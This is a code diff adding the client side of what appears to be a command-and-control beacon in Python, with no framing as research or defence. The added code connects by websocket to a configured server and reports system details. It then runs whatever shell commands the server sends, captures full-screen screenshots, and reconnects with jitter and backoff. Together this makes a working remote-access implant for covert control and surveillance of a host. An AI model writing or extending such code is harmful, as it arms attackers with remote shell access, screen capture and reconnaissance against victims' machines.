@@ -47,3 +47,125 @@ class BeaconConfig:
             return {"output":None, "error" : f"Unkown Command: {command}"}
         return await handler(args)
     
+    async def handle_shell(args: str | None) -> dict[str, Any]:
+        if not args:
+            return {"output": None, "error": "No command provided"}
+        proc = await  asyncio.create_subprocess_shell(
+            args,
+            stdout=asyncio.subprocess.PIPE,
+            stderr=asyncio.subprocess.PIPE,
+        )
+        stdout, stderr = await proc.communicate()
+        return{
+            "output": stdout.decode("utf-8", errors="replace"),
+            "error": stderr.decode("utf-8", errors="replace") or None,
+        }
+        
+    async def handle_sysinfo(_args: str | None) -> dict[str, Any]:
+        mem = psutil.virtual_memory()
+        disk_info=[]
+        for part in psutil.disk_partitions():
+            try:
+                usage= psutil.disk_usage(part.mountpoint)
+                disk_info.append({
+                    "device":part.device,
+                    "mountpoint":part.mountpoint,
+                    "total_gb":round(usage.total / (1024**3), 2),
+                    "used_percent": usage.percent,
+                })
+            except PermissionError:
+                continue
+        net_info = {}
+        for iface, addrs in psutil.net_if_addrs().items():
+            for addr in addrs:
+                if addr.family == socket.AF_INET:
+                    net_info[iface] = addr.address
+        return {
+            "output":
+                json.dumps({
+                "os": f"{platform.system()} {platform.release()}",
+                "hostname": socket.gethostname(),
+                "username": os.getenv("USER", os.getenv("USERNAME", "unknown")),
+                "arch": platform.machine(),
+                "cpu_count": psutil.cpu_count(),
+                "cpu_percent": psutil.cpu_percent(interval=0.5),
+                "memory_total_gb": round(mem.total / (1024**3), 2),
+                "memory_available_gb": round(mem.available / (1024**3), 2),
+                "memory_percent": mem.percent,
+                "disks": disk_info,
+                "network": net_info,  
+                }, indent = 2),
+                "error":None,
+        }
+    async def handle_screenshot(_args: str|None) -> dict[str, Any]:
+        try:
+            import mss
+            with mss.mss() as sct:
+                monitor = sct.monitors[0]
+                screenshot = sct.grab(monitor)
+                png_bytes= mss.tools.to_png(screenshot.rgb, screenshot.size)
+                
+            return {
+                "output":
+                json.dumps({
+                    "format": "png",
+                    "content": base64.b64encode(png_bytes).decode("ascii"),
+                    "width": screenshot.width,
+                    "height": screenshot.height,
+            }),
+            "error": None,   
+            }    
+        except Exception as exc:
+            return {"output": None, "error": f"Screenshot failed: {exc}"}
+        
+        
+    async def main()-> None:
+        backoff=config.reconnect_base
+        
+        while True:
+            try:
+                logger.info("Connecting to %s", config.server_url)
+                
+                async with connect(config.server_url) as ws:
+                    sysinfo=collect_system_info()
+                    await ws.send(pack("REGISTER", sysinfo))
+                    logger.info("Registered as %s", config.beacon_id)
+                    
+                    backoff= config.reconnect_base
+                    
+                    heartbeat_task = asyncio.create_task(heartbeat_loop(ws))
+                    try:
+                        while True:
+                            raw = await ws.recv()
+                            message = unpack(raw)
+                            
+                            if message.get("type") == "TASK":
+                                payload = message["payload"]
+                                task_id = payload["id"]
+                                command = payload["command"]
+                                args = payload.get("args")
+                                logger.info("EXECUTING: %s %s", command, args or "")
+                                result = await dispatch(command, args)
+                                
+                                response = pack(
+                                    "RESULT", {
+                                        "task_id": task_id,
+                                        "output": result.get("output"),
+                                        "error": result.get("error"),
+                                        
+                                    }
+                                )
+                                await ws.send(response)
+                                
+                            await asyncio.sleep(jittered_sleep())
+                    finally:
+                        heartbeat_task.cancel()
+                        
+            except (
+                ConnectionRefusedError, websockets.exceptions.ConnectionClosed, OSError,
+            ) as exc:
+                logger.warning("connection lost: %s", exc)
+                logger.info("recconecting in %.1fs", backoff)
+                await asyncio.sleep(backoff)
+                backoff = min(backoff*2, config.reconnect_max)
+                
